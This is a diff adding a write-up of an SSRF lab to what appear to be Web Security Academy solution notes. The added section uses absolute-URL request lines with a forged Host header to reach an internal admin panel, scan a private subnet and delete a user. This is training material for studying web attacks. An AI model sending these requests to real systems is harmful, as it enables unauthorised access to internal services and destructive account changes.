@@ -859,6 +859,25 @@ GET /admin/delete?csrf=QCT5OmPeAAPnyTKyETt29LszLL7CbPop&username=carlos
 
 ---
 
+### SSRF via flawed request parsing
+
+**Methodology:** The Host header is validated, but supplying an absolute URL in the request line bypasses it — the app then validates the URL and routes based on the Host. Use the Host header to scan `192.168.0.0/24` for the admin host, then target `/admin/delete` via the absolute URL.
+
+**Payload(s):**
+
+Absolute URL in request line + arbitrary Host (confirm SSRF with Collaborator):
+```
+GET https://YOUR-LAB-ID.web-security-academy.net/
+Host: BURP-COLLABORATOR-SUBDOMAIN
+```
+
+Final delete (absolute URL to /admin/delete, grab CSRF + cookie, change method to POST):
+```
+GET https://YOUR-LAB-ID.web-security-academy.net/admin/delete?csrf=QCT5OmPeAAPnyTKyETt29LszLL7CbPop&username=carlos
+```
+
+---
+
 ## Business logic vulnerabilities
 
 ### Authentication bypass via flawed state machine
